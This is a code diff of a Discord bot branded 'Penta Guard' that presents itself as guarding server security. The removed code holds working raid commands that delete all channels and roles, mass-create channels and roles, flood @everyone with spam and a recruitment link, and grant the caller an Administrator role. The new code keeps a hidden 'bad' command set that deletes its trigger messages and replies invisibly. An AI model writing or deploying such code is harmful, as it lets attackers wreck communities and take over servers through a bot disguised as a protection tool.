@@ -1,378 +1,780 @@
-const Discord = require("discord.js")
-const client = new Discord.Client();
-const config = require('./config.json');
-const proxy = require('./proxy.json');
+﻿require("dotenv").config();
 
-//  [----------------------------CONFIG BOT----------------------]  //
+const {
+  Client,
+  Collection,
+  GatewayIntentBits,
+  Partials,
+  Events,
+  EmbedBuilder,
+  PermissionFlagsBits,
+} = require("discord.js");
+const path = require("path");
+const config = require("./src/utils/config");
+const { createLogger } = require("./src/utils/logger");
+const { TaskQueue } = require("./src/utils/queue");
+const { loadPrefixedCommands, loadSlashCommands } = require("./src/utils/commandLoader");
+const { registerSlash } = require("./src/utils/registerSlash");
+const { canUseCommand, isOwner } = require("./src/utils/guards");
+const { JsonStore } = require("./src/utils/store");
+const { createCooldownManager, createRateLimiter } = require("./src/utils/limits");
+const {
+  fetchApplicationInfo,
+  detectEnabledPrivilegedIntents,
+  reportRequestedIntents,
+  disabledIntentsFromRequested,
+  formatAvailability,
+} = require("./src/utils/intents");
+const { ask, wantsContinue } = require("./src/utils/prompt");
+const { t } = require("./src/utils/i18n");
+const { startPanel } = require("./web/panel");
 
-var token = config.token;
+const logger = createLogger({ level: config.logLevel });
+const store = new JsonStore({ dir: config.dataDir, fileName: config.dbFile });
+const cooldowns = createCooldownManager(store);
+const rateLimiter = createRateLimiter(store, config.userRateLimit);
+const queue = new TaskQueue({ concurrency: 2, minIntervalMs: 350, maxRetries: 3, logger });
 
-const token_bot = token;
+const REQUESTED_INTENTS = [
+  "Guilds",
+  "GuildMessages",
+  "MessageContent",
+  "GuildMembers",
+  "DirectMessages",
+];
 
-var globalTunnel = require('global-tunnel');
- 
-globalTunnel.initialize({
-  host: proxy.host,
-  port: proxy.puerto,
-  sockets: 50 // optional pool size for each http and https
+const GATEWAY_INTENT_BITS = {
+  Guilds: GatewayIntentBits.Guilds,
+  GuildMembers: GatewayIntentBits.GuildMembers,
+  GuildModeration: GatewayIntentBits.GuildModeration,
+  GuildEmojisAndStickers: GatewayIntentBits.GuildEmojisAndStickers,
+  GuildIntegrations: GatewayIntentBits.GuildIntegrations,
+  GuildWebhooks: GatewayIntentBits.GuildWebhooks,
+  GuildInvites: GatewayIntentBits.GuildInvites,
+  GuildVoiceStates: GatewayIntentBits.GuildVoiceStates,
+  GuildPresences: GatewayIntentBits.GuildPresences,
+  GuildMessages: GatewayIntentBits.GuildMessages,
+  GuildMessageReactions: GatewayIntentBits.GuildMessageReactions,
+  GuildMessageTyping: GatewayIntentBits.GuildMessageTyping,
+  DirectMessages: GatewayIntentBits.DirectMessages,
+  DirectMessageReactions: GatewayIntentBits.DirectMessageReactions,
+  DirectMessageTyping: GatewayIntentBits.DirectMessageTyping,
+  MessageContent: GatewayIntentBits.MessageContent,
+  GuildScheduledEvents: GatewayIntentBits.GuildScheduledEvents,
+  AutoModerationConfiguration: GatewayIntentBits.AutoModerationConfiguration,
+  AutoModerationExecution: GatewayIntentBits.AutoModerationExecution,
+  GuildMessagePolls: GatewayIntentBits.GuildMessagePolls,
+  DirectMessagePolls: GatewayIntentBits.DirectMessagePolls,
+};
+
+const safeCommands = loadPrefixedCommands(path.join(__dirname, "commands/prefix"), { category: "safe", prefixType: "safe" });
+const badCommands = loadPrefixedCommands(path.join(__dirname, "commands/prefix_bad"), { category: "bad", prefixType: "bad" });
+const safeSlash = loadSlashCommands(path.join(__dirname, "commands/slash"));
+
+const badSlashEnabled =
+  config.enableBadSlashCommands &&
+  !config.safeMode &&
+  !config.disableBadCommands;
+
+const badSlash = badSlashEnabled
+  ? loadSlashCommands(path.join(__dirname, "commands/slash_bad"))
+  : { commands: new Collection(), definitions: [] };
+
+const slashCommands = new Collection([...safeSlash.commands, ...badSlash.commands]);
+const slashDefinitions = [...safeSlash.definitions, ...badSlash.definitions];
+
+logger.info("Slash bad commands", {
+  enabled: badSlashEnabled,
+  registered: badSlash.definitions.length,
+  reason: badSlashEnabled ? null : "ENABLE_BAD_SLASH_COMMANDS=false o SAFE_MODE/DISABLE_BAD_COMMANDS=true",
 });
-    
-//  [----------------------------[BOT]----------------------]  //
-client.on('ready', () => {
-console.log(`Logged in as ${client.user.tag}!`);
-client.user.setActivity('La seguridad de tu servidor', { type: 'WATCHING' });
-});
 
-//no se daña si le envian md al bot
-client.on('message', async (message) => {
-  if (message.channel.type === 'dm' && !message.author.bot) {
-    try {
-      console.log(`Mensaje recibido en DM de ${message.author.tag}: ${message.content}`);
-    } catch (error) {
-      console.error('Error al procesar el mensaje en DM:', error);
-    }
+let activeIntentNames = [...REQUESTED_INTENTS];
+let client;
+
+function buildClient(intentNames) {
+  const bits = intentNames.map((name) => GATEWAY_INTENT_BITS[name]).filter((v) => typeof v === "number");
+  return new Client({ intents: bits, partials: [Partials.Channel] });
+}
+
+function setupProxy() {
+  const { host, port, sockets } = config.proxy;
+  if (!host || !Number.isFinite(port) || port <= 0) return;
+  try {
+    const globalTunnel = require("global-tunnel");
+    globalTunnel.initialize({ host, port, sockets: Number(sockets) > 0 ? Number(sockets) : 50 });
+    logger.info(`Proxy habilitado ${host}:${port}`);
+  } catch (error) {
+    logger.error("No se pudo inicializar proxy", { error: error.message });
   }
-});
+}
 
-process.on('unhandledRejection', (error) => {
-  console.error('Error no controlado:', error);
-});
+setupProxy();
 
-process.on('uncaughtException', (error) => {
-  console.error('Excepción no capturada:', error);
-});
+function isDm(message) {
+  return !message.guild;
+}
 
+function isPassiveGuild(guild) {
+  return Boolean(guild && config.passiveGuildSet.has(String(guild.id)));
+}
 
-//  [----------------------------[$START]----------------------]  //
-
-client.on("message", async  message => {
-if(message.author.bot) return;
-
-if(message.content === '$start') {
-
-  await message.delete();
-
-  message.guild.channels.cache.forEach(channel => channel.delete())
-
-    for (let i = 0; i <= 50; i++) {
-      
-     await message.guild.channels.create("raidedbypentaguard", {
-
-
-    })}}});
-
-
-
-
-//  [----------------------------[$SPAM]----------------------]  //
-
-  client.on("message", async message => {
-  if (message.author.bot) return;
-  const args = message.content
-    .slice()
-    .trim()
-    .split(/ +/g);
-
-const command = args.shift().toLowerCase();
-
-  if (command=== '$spam') {
-    message.delete();
-
-
-
-    console.log(`Hey owner. Comando: "$spam" ejecutado por ${message.author.tag}. ID ${message.author.id}`);
-
-
-      message.guild.channels.cache.filter(r => r.type === "text").forEach(channel => {
-
-
-        const messages = Array(10).fill(`nukeado por Penta Guard. https://discord.gg/7bnf3mk9nj @everyone`);
-
-        return Promise.all(messages.map(msg => channel.send(msg)));
-
-      })}});
-
-
-//  [----------------------------[$BYPASS]----------------------]  //
-client.on("message", message => {
-if(message.author.bot) return;
-
-if(message.content === '$bypass') {
-
-  message.guild.channels.cache.forEach(channel => channel.setName("bypassed-by-penta-guard")
-                                        .then(channel => {
-
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                          channel.send("**PENTA GUARD ESTA AQUI**. Penta Guard ha destruido tu servidor. Unete a Penta Guard Community  https://discord.gg/7bnf3mk9nj @everyone");
-                                        })
-
-                                        )}});
-
-//  [----------------------------[$PING]----------------------]  //
-
-  client.on('message', async (message) => {
-    if (message.author.bot) return;
-
-    if (message.content === '.ping') {
-      const msg = await message.channel.send(`🏓 Ping...`);
-
-      const embed = new Discord.MessageEmbed()
-        .setTitle('Pong!')
-        .setDescription(`Ping: ${client.ws.ping}ms`)
-        .setColor('#0099ff');
-
-      msg.delete();
-
-      message.channel.send(embed);
+async function acknowledgeSilently(interaction) {
+  try {
+    if (!interaction.deferred && !interaction.replied) {
+      await interaction.deferReply({ ephemeral: true });
     }
-  }); 
+    await interaction.deleteReply().catch(() => null);
+  } catch (_) {}
+}
 
+async function safeReplyMessage(message, content) {
+  try {
+    if (!message.channel) return null;
+    if (typeof content === "string") return await message.channel.send({ content });
+    if (content instanceof EmbedBuilder) return await message.channel.send({ embeds: [content] });
+    if (content && typeof content === "object") return await message.channel.send(content);
+    return await message.channel.send({ content: String(content) });
+  } catch (error) {
+    logger.warn("No se pudo responder mensaje", { error: error.message, channel: message.channel && message.channel.id });
+    return null;
+  }
+}
 
-//  [----------------------------[$ADMIN]----------------------]  //
+async function safeDeleteMessage(message) {
+  if (!message || !message.deletable) return;
+  try {
+    await message.delete();
+  } catch (_) {}
+}
 
-client.on("message", async msg => {
+function buildMessageContext(message, command, args) {
+  return {
+    source: "prefix",
+    client,
+    message,
+    channel: message.channel,
+    guild: message.guild || null,
+    member: message.member || null,
+    user: message.author,
+    args,
+    commandName: command.name,
+    config,
+    logger,
+    queue,
+    store,
+    safeCommands,
+    badCommands,
+    slashCommands,
+    activeIntentNames,
+    t,
+    isOwner: isOwner(message.author.id),
+    reply: (content) => safeReplyMessage(message, content),
+    replySafe: (content) => safeReplyMessage(message, content),
+    safeDelete: () => safeDeleteMessage(message),
+  };
+}
 
+function cleanInteractionPayload(payload, allowEphemeral) {
+  const data = typeof payload === "string" ? { content: payload } : { ...(payload || {}) };
+  if (!allowEphemeral) delete data.ephemeral;
+  delete data.flags;
+  return data;
+}
 
-  if (msg.author.bot) return;
-  if (msg.content.toLowerCase().startsWith('$admin')) {
-    msg.delete();
-    let rol = await msg.guild.roles.create({
-      data: {
-        name: ".",
-        color: "B9BBBE",
-        permissions: "ADMINISTRATOR",
-        hoisted: false
+async function replyInteraction(interaction, payload) {
+  if (interaction.deferred) {
+    return interaction.editReply(cleanInteractionPayload(payload, false));
+  }
+  if (interaction.replied) {
+    return interaction.followUp(cleanInteractionPayload(payload, true));
+  }
+  return interaction.reply(cleanInteractionPayload(payload, true));
+}
+
+async function silentStart(interaction) {
+  try {
+    if (interaction.deferred || interaction.replied) return true;
+    await interaction.deferReply({ ephemeral: true });
+    return true;
+  } catch (_) {
+    return false;
+  }
+}
+
+async function silentFinish(interaction) {
+  try {
+    if (interaction.deferred || interaction.replied) {
+      await interaction.deleteReply().catch(() => null);
+    }
+  } catch (_) {}
+}
+
+function buildSlashContext(interaction, command) {
+  return {
+    source: "slash",
+    client,
+    interaction,
+    guild: interaction.guild || null,
+    channel: interaction.channel || null,
+    member: interaction.member || null,
+    user: interaction.user,
+    commandName: command.name,
+    config,
+    logger,
+    queue,
+    store,
+    safeCommands,
+    badCommands,
+    slashCommands,
+    activeIntentNames,
+    t,
+    getOption: (name) => {
+      try {
+        return interaction.options.get(name)?.value;
+      } catch (_) {
+        return undefined;
       }
-    })
+    },
+    getString: (name, required = false) => interaction.options.getString(name, required),
+    getInteger: (name, required = false) => interaction.options.getInteger(name, required),
+    getBoolean: (name, required = false) => interaction.options.getBoolean(name, required),
+    getUserOption: (name, required = false) => interaction.options.getUser(name, required),
+    getMemberOption: (name) => interaction.options.getMember(name),
+    getRoleOption: (name, required = false) => interaction.options.getRole(name, required),
+    getChannelOption: (name, required = false) => interaction.options.getChannel(name, required),
+    getSubcommand: () => {
+      try {
+        return interaction.options.getSubcommand(false);
+      } catch (_) {
+        return null;
+      }
+    },
+    reply: (payload) => replyInteraction(interaction, payload),
+    replySafe: (payload) => replyInteraction(interaction, payload),
+    defer: (opts = {}) => interaction.deferReply(opts),
+    silentStart: () => silentStart(interaction),
+    silentFinish: () => silentFinish(interaction),
+    deleteReply: () => interaction.deleteReply().catch(() => null),
+  };
+}
 
-    msg.member.roles.add(rol)
-      .then(function(role) {
-        msg.member.addRole(role);
-        if (msg.deletable) msg.delete().catch(e => { });
-      })
-      .catch(e => { });
+function checkLimits(userId, commandName) {
+  if (isOwner(userId)) return { ok: true };
+  const rl = rateLimiter.check(userId);
+  if (!rl.allowed) {
+    return { ok: false, reason: `Rate limit de usuario: espera ${Math.ceil(rl.resetInMs / 1000)}s.` };
   }
-});
-
-//  [----------------------------[$NUKE]----------------------]  //
-
-client.on("message", message => {
-  if (message.author.bot) return;
-
-  if (message.content === '$nuke') {
-
-    message.delete()
-    message.guild.channels.cache.forEach(channel => channel.delete());
-    message.guild.channels.create(`fucked-by-penta-guard`, {
-      type: 'text'
-    }).then(channel => {
-      channel.send("Nuked by pentaguard https://discord.gg/7bnf3mk9nj @everyone")
-    })
+  const cd = cooldowns.check(userId, commandName, config.cooldownMs);
+  if (!cd.ok) {
+    return { ok: false, reason: `Cooldown: espera ${Math.ceil(cd.remainingMs / 1000)}s.` };
   }
-})
+  return { ok: true };
+}
 
-//  [----------------------------[$DELETEROL]----------------------]  //
+async function runAutomod(message) {
+  try {
+    if (!message.guild || !message.author || message.author.bot) return;
+    const cfg = store.getAutomod(message.guild.id);
+    if (!config.automod.enabled || !cfg.enabled) return;
 
-client.on("message", message => {
+    const content = String(message.content || "").toLowerCase();
+    const reasons = [];
+    const keywords = [
+      ...(Array.isArray(config.automod.keywords) ? config.automod.keywords : []),
+      ...(Array.isArray(cfg.keywords) ? cfg.keywords : []),
+    ]
+      .map((word) => String(word).trim().toLowerCase())
+      .filter(Boolean);
 
+    if (keywords.some((word) => content.includes(word))) reasons.push("keyword");
 
-  if (message.author.bot) return;
+    const mentions = message.mentions && message.mentions.users ? message.mentions.users.size : 0;
+    if (config.automod.maxMentions > 0 && mentions > config.automod.maxMentions) {
+      reasons.push("mass-mentions");
+    }
 
-  if (message.content === ('$deleterol')) {
-    message.delete()
-    message.guild.roles.cache.map(roles => roles.delete());
+    const rate = store.hitRateLimit(
+      message.author.id,
+      1000,
+      config.automod.maxMessagesPerSecond,
+      Date.now(),
+      "automod"
+    );
+    if (!rate.allowed) reasons.push("spam");
+
+    if (!reasons.length) return;
+
+    await safeDeleteMessage(message);
+    store.addModlog(message.guild.id, {
+      type: "automod",
+      ts: Date.now(),
+      targetId: message.author.id,
+      targetTag: message.author.tag,
+      reasons,
+      channelId: message.channel ? message.channel.id : null,
+      contentPreview: content.slice(0, 200),
+    });
+    store.addAudit(message.guild.id, {
+      type: "automod_action",
+      by: message.author.id,
+      byTag: message.author.tag,
+      reasons,
+    });
+    logger.warn("Auto-mod accion", {
+      guild: message.guild.id,
+      user: message.author.id,
+      reasons,
+    });
+  } catch (error) {
+    logger.error("runAutomod fallo", { error: error.message });
   }
-});
+}
 
-//  [----------------------------[$CREATEROLE]----------------------]  //
+async function handleButton(interaction) {
+  try {
+    if (!interaction.isButton()) return;
+    const parts = String(interaction.customId || "").split(":");
+    const kind = parts[0];
+    const id = parts[1];
 
-client.on("message", message => {
+    if (kind === "ticket_close") {
+      const guild = interaction.guild;
+      if (!guild) return interaction.reply({ content: t("guildOnly"), ephemeral: true });
 
-  if (message.author.bot) return;
+      const ticket = store.getTicket(guild.id, id);
+      if (!ticket || ticket.closed) {
+        return interaction.reply({ content: t("notFound"), ephemeral: true });
+      }
 
-  if (message.content === '$createrol') {
-    message.delete()
-    for (let i = 0; i <= 150; i++) {
-      message.guild.roles.create({ data: { name: `raided-by-pentaguard`, color: '#000001', }, reason: 'raided by penta guard', })
-    };
+      const canClose =
+        ticket.userId === interaction.user.id ||
+        Boolean(interaction.member && interaction.member.permissions.has(PermissionFlagsBits.ManageChannels));
+      if (!canClose) {
+        return interaction.reply({ content: t("ownerOnly"), ephemeral: true });
+      }
+
+      store.closeTicket(guild.id, id, interaction.user.id);
+      const channel = guild.channels.cache.get(id);
+      if (channel) {
+        await queue.push(() => channel.delete().catch(() => null), {
+          label: `ticket:close:${id}`,
+        });
+      }
+      store.addAudit(guild.id, {
+        type: "ticket_close",
+        by: interaction.user.id,
+        byTag: interaction.user.tag,
+        channelId: id,
+      });
+      return interaction.reply({ content: t("ticketClosed"), ephemeral: true });
+    }
+
+    if (kind === "poll_vote") {
+      const option = Number(parts[2]);
+      if (!Number.isInteger(option) || option < 0 || option > 1) {
+        return interaction.reply({ content: t("invalidAmount"), ephemeral: true });
+      }
+      const poll = store.votePoll(interaction.guild.id, id, interaction.user.id, option);
+      if (!poll) return interaction.reply({ content: t("notFound"), ephemeral: true });
+      store.addAudit(interaction.guild.id, {
+        type: "poll_vote",
+        by: interaction.user.id,
+        byTag: interaction.user.tag,
+        pollId: id,
+        option,
+      });
+      return interaction.reply({ content: t("done"), ephemeral: true });
+    }
+  } catch (error) {
+    logger.error("handleButton fallo", { error: error.message });
+    try {
+      if (interaction.isRepliable()) {
+        await interaction.reply({ content: t("error"), ephemeral: true });
+      }
+    } catch (_) {}
   }
-});
+}
 
-//  [----------------------------[$FUCK]----------------------]  //
+async function handlePrefixCommand(message, raw, prefix, collection) {
+  const withoutPrefix = raw.slice(prefix.length).trim();
+  if (!withoutPrefix) return false;
 
-client.on("message", async message => {
-  if (message.author.bot) return;
+  const parts = withoutPrefix.split(/\s+/);
+  const name = (parts.shift() || "").toLowerCase();
+  const args = parts;
+  const command = collection.get(name);
+  if (!command) return false;
 
-  if (message.content === '$fuck') {
-    message.delete();
+  const ctx = buildMessageContext(message, command, args);
+  const isBad = command.prefixType === "bad" || collection === badCommands;
 
-    
-    for (let i = 0; i <= 100; i++) {
-      message.guild.channels.create(` ̷	𝕡𝕨𝕟𝕖𝕕𝕓𝕪𝕡𝕖𝕟𝕥𝕒𝕘𝕦𝕒𝕣𝕕` , {
-        type: 'text'
-      }).then(channel => {
-        const messages = Array(50).fill("**pwned by Penta Guard**, Penta Guard pwned your server https://discord.gg/7bnf3mk9nj @everyone");
-        return Promise.all(messages.map(msg => channel.send(msg)));
+  const allowed = canUseCommand(ctx, command);
+  if (!allowed.ok) {
+    if (isBad) {
+      await ctx.safeDelete();
+      logger.warn("Comando ñ: denegado", {
+        cmd: command.name,
+        userId: message.author.id,
+        reason: allowed.reason,
+      });
+    } else {
+      await ctx.reply(allowed.reason);
+    }
+    return true;
+  }
+
+  const limits = checkLimits(message.author.id, `${command.prefixType || "safe"}:${command.name}`);
+  if (!limits.ok) {
+    if (isBad) {
+      await ctx.safeDelete();
+      logger.warn("Comando ñ: limitado", {
+        cmd: command.name,
+        userId: message.author.id,
+        reason: limits.reason,
+      });
+    } else {
+      await ctx.reply(limits.reason);
+    }
+    return true;
+  }
+
+  logger.info("Comando prefijo", {
+    cmd: command.name,
+    prefix,
+    user: message.author.tag,
+    userId: message.author.id,
+    guild: message.guild ? message.guild.id : "dm",
+  });
+
+  if (message.guild) {
+    store.addAudit(message.guild.id, {
+      type: `cmd:${command.prefixType || "safe"}:${command.name}`,
+      by: message.author.id,
+      byTag: message.author.tag,
+      source: "prefix",
+    });
+  }
+
+  try {
+    await command.execute(ctx);
+  } catch (error) {
+    logger.error("Error ejecutando comando prefijo", {
+      command: command.name,
+      error: error.message,
+      stack: error.stack,
+    });
+    if (!isBad) {
+      await ctx.reply("Ocurrio un error ejecutando el comando.");
+    }
+  }
+  return true;
+}
+
+function registerHandlers() {
+  store.onAudit = async (guildId, entry) => {
+    const channelId = store.getAuditChannel();
+    if (!channelId) return;
+    const channel = client.channels.cache.get(channelId);
+    if (!channel || typeof channel.send !== "function") return;
+
+    const embed = new EmbedBuilder()
+      .setTitle("Audit")
+      .setColor(0x95a5a6)
+      .addFields(
+        { name: "Tipo", value: String(entry.type || "unknown"), inline: true },
+        { name: "Usuario", value: String(entry.byTag || entry.by || "?"), inline: true },
+        { name: "Fuente", value: String(entry.source || "system"), inline: true },
+        { name: "Detalle", value: JSON.stringify(entry).slice(0, 900), inline: false }
+      )
+      .setTimestamp(new Date(entry.ts || Date.now()));
+
+    await channel.send({ embeds: [embed] }).catch(() => null);
+  };
+
+  client.once(Events.ClientReady, async () => {
+    logger.info(`Conectado como ${client.user.tag}`);
+    try {
+      client.user.setActivity(config.activity, { type: 3 });
+    } catch (_) {}
+
+    logger.info(formatAvailability(activeIntentNames, { badSlashEnabled }));
+
+    try {
+      await registerSlash({ client, config, definitions: slashDefinitions, logger });
+    } catch (error) {
+      logger.error("No se pudieron registrar slash commands", {
+        error: error.message,
+        stack: error.stack,
       });
     }
 
+    setInterval(() => {
+      try {
+        const changed = store.cleanup(config.dataRetentionMs);
+        if (changed) logger.info("Persistencia limpiada", store.stats());
+      } catch (error) {
+        logger.warn("Fallo limpieza persistencia", { error: error.message });
+      }
+    }, config.cleanupIntervalMs).unref?.();
+
+    setInterval(async () => {
+      try {
+        for (const { guildId, reminder } of store.dueReminders()) {
+          try {
+            const user = await client.users.fetch(reminder.userId);
+            await user.send(`Recordatorio: ${reminder.message}`);
+            logger.info("Recordatorio enviado", { guild: guildId, user: reminder.userId });
+          } catch (error) {
+            logger.warn("No se pudo enviar recordatorio", {
+              guild: guildId,
+              user: reminder.userId,
+              error: error.message,
+            });
+          }
+          store.markReminderDone(guildId, reminder.id);
+        }
+
+        for (const { guildId, entry } of store.dueTempRoles()) {
+          const guild = client.guilds.cache.get(guildId);
+          if (!guild) {
+            store.markTempRoleDone(guildId, entry.id);
+            continue;
+          }
+          const member = await guild.members.fetch(entry.userId).catch(() => null);
+          const role = guild.roles.cache.get(entry.roleId);
+          if (member && role) {
+            await member.roles.remove(role, "temprole expirado").catch(() => null);
+          }
+          store.markTempRoleDone(guildId, entry.id);
+        }
+      } catch (error) {
+        logger.error("Jobs fallo", { error: error.message });
+      }
+    }, config.jobsIntervalMs).unref?.();
+
+    if (config.webPanel.enabled) {
+      startPanel({ config, store, client, queue, logger, slashCommands });
+    }
+  });
+
+  client.on(Events.MessageCreate, async (message) => {
+    try {
+      if (!message || !message.author || message.author.bot) return;
+
+      if (isDm(message)) {
+        logger.info("DM recibida", {
+          from: message.author.tag,
+          id: message.author.id,
+          content: message.content || "",
+        });
+        return;
+      }
+
+      await runAutomod(message);
+
+      const raw = (message.content || "").trim();
+      if (!raw) return;
+
+      if (raw.toLowerCase() === ".ping") {
+        await handlePrefixCommand(message, `${config.prefixSafe}ping`, config.prefixSafe, safeCommands);
+        return;
+      }
+
+      if (raw.startsWith(config.prefixBad)) {
+        if (config.safeMode || config.disableBadCommands || isPassiveGuild(message.guild)) {
+          await safeDeleteMessage(message);
+          logger.warn("Comando ñ: ignorado", {
+            userId: message.author.id,
+            guild: message.guild ? message.guild.id : null,
+            reason: isPassiveGuild(message.guild) ? "guild pasivo" : "modo seguro",
+          });
+          return;
+        }
+        await handlePrefixCommand(message, raw, config.prefixBad, badCommands);
+        return;
+      }
+
+      if (raw.startsWith(config.prefixSafe)) {
+        await handlePrefixCommand(message, raw, config.prefixSafe, safeCommands);
+        return;
+      }
+    } catch (error) {
+      logger.error("Error en handler messageCreate", {
+        error: error.message,
+        stack: error.stack,
+      });
+    }
+  });
+
+  client.on(Events.InteractionCreate, async (interaction) => {
+    try {
+      if (interaction.isButton()) {
+        await handleButton(interaction);
+        return;
+      }
+
+      if (!interaction.isChatInputCommand()) return;
+      const name = interaction.commandName.toLowerCase();
+      const command = slashCommands.get(name);
+      if (!command) {
+        await replyInteraction(interaction, {
+          content: "Comando no encontrado.",
+          ephemeral: true,
+        });
+        return;
+      }
+
+      if (command.category === "bad" && isPassiveGuild(interaction.guild)) {
+        logger.warn("Slash bad ignorado en guild pasivo", {
+          cmd: command.name,
+          guild: interaction.guild ? interaction.guild.id : null,
+          user: interaction.user.id,
+        });
+        await acknowledgeSilently(interaction);
+        return;
+      }
+
+      const ctx = buildSlashContext(interaction, command);
+      const allowed = canUseCommand(ctx, command);
+      if (!allowed.ok) {
+        await ctx.reply({ content: allowed.reason, ephemeral: true });
+        return;
+      }
+
+      const limitKey = command.category === "bad" ? `slash-bad:${command.name}` : `slash:${command.name}`;
+      const limits = checkLimits(ctx.user.id, limitKey);
+      if (!limits.ok) {
+        await ctx.reply({ content: limits.reason, ephemeral: true });
+        return;
+      }
+
+      logger.info("Slash command", {
+        cmd: command.name,
+        user: ctx.user ? ctx.user.tag : "unknown",
+        userId: ctx.user ? ctx.user.id : null,
+        guild: ctx.guild ? ctx.guild.id : null,
+      });
+
+      if (ctx.guild) {
+        store.addAudit(ctx.guild.id, {
+          type: `cmd:${command.category === "bad" ? "bad" : "slash"}:${command.name}`,
+          by: ctx.user.id,
+          byTag: ctx.user.tag,
+          source: "slash",
+        });
+      }
+
+      await command.execute(ctx);
+    } catch (error) {
+      logger.error("Error en interactionCreate", {
+        error: error.message,
+        stack: error.stack,
+      });
+      try {
+        if (interaction.isRepliable()) {
+          await replyInteraction(interaction, {
+            content: "Ocurrio un error ejecutando el comando.",
+            ephemeral: true,
+          });
+        }
+      } catch (_) {}
+    }
+  });
+}
+
+async function loginWith(intentNames) {
+  activeIntentNames = [...intentNames];
+  client = buildClient(activeIntentNames);
+  registerHandlers();
+  return client.login(config.token);
+}
+
+function isDisallowedIntentsError(error) {
+  const message = String(error && error.message || "").toLowerCase();
+  return message.includes("disallowed intents") || message.includes("4014") || message.includes("privileged intents");
+}
+
+async function run() {
+  if (!config.token || config.token === "PON_TU_TOKEN_AQUI") {
+    logger.error("Falta DISCORD_TOKEN en .env");
+    process.exit(1);
   }
+
+  try {
+    await loginWith(REQUESTED_INTENTS);
+    return;
+  } catch (error) {
+    if (!isDisallowedIntentsError(error)) {
+      logger.error("Login fallo", { error: error.message });
+      process.exit(1);
+    }
+  }
+
+  logger.error("Login fallo: Used disallowed intents");
+
+  let enabledPrivileged;
+  try {
+    const app = await fetchApplicationInfo(config.token);
+    enabledPrivileged = detectEnabledPrivilegedIntents(app.flags);
+    logger.info(`App: ${app.name || "desconocida"} (${app.id || "sin id"}) flags=${app.flags}`);
+  } catch (error) {
+    logger.error("No se pudo consultar application info", { error: error.message });
+    enabledPrivileged = {
+      GuildMembers: false,
+      GuildPresences: false,
+      MessageContent: false,
+    };
+  }
+
+  logger.info(reportRequestedIntents(REQUESTED_INTENTS, enabledPrivileged));
+
+  const disabled = disabledIntentsFromRequested(REQUESTED_INTENTS, enabledPrivileged);
+  const reducedIntents = REQUESTED_INTENTS.filter((name) => !disabled.includes(name));
+
+  if (!process.stdin.isTTY) {
+    logger.error("Sin TTY para confirmar. Arrancando con intents reducidos.", {
+      disabled,
+      reducedIntents,
+    });
+    logger.info(formatAvailability(reducedIntents, { badSlashEnabled }));
+    try {
+      await loginWith(reducedIntents);
+    } catch (error) {
+      logger.error("Login fallo con intents reducidos", { error: error.message });
+      process.exit(1);
+    }
+    return;
+  }
+
+  const answer = await ask("\nPulsa ENTER para continuar con los intents reducidos, o escribe 'n' para salir: ");
+  if (!wantsContinue(answer)) {
+    logger.error("Arranque cancelado por el usuario");
+    process.exit(1);
+  }
+
+  logger.info(formatAvailability(reducedIntents, { badSlashEnabled }));
+
+  try {
+    await loginWith(reducedIntents);
+  } catch (error) {
+    logger.error("Login fallo con intents reducidos", { error: error.message });
+    process.exit(1);
+  }
+}
+
+process.on("unhandledRejection", (error) => {
+  logger.error("unhandledRejection", {
+    error: error && error.message ? error.message : String(error),
+    stack: error && error.stack,
+  });
 });
 
-//  [----------------------------[$mdall]----------------------]  //
-
-// client.on("message", message => {
-//   if (message.author.bot) return;
-
-//  if (message.content === '$mdall') {
-//  message.delete();
-
-
-//   message.guild.members.cache.forEach(member => { 
-//     for (let i = 0; i <= 50; i++) { 
-//          member.send({ 
-//               embed: { 
-//                    description: `*| Servidor destruido por Penta Guard. Unete a Penta Guard para raidear servidores.*`, 
-//                    author: { 
-//                         name: 'Penta Guard on Top', 
-//                         url: 'https://discord.gg/7bnf3mk9nj', 
-//                         icon_url: 'https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&' 
-//                    }, 
-//                    thumbnail: { 
-
-//                    }, 
-//                    footer: { 
-//                         text: 'Penta Guard On Top', 
-//                         icon_url: 'https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&' 
-//                    }, 
-//                    color: 0x0000 
-//               } 
-//          }); 
-//     } 
-// });
-//    }});
-
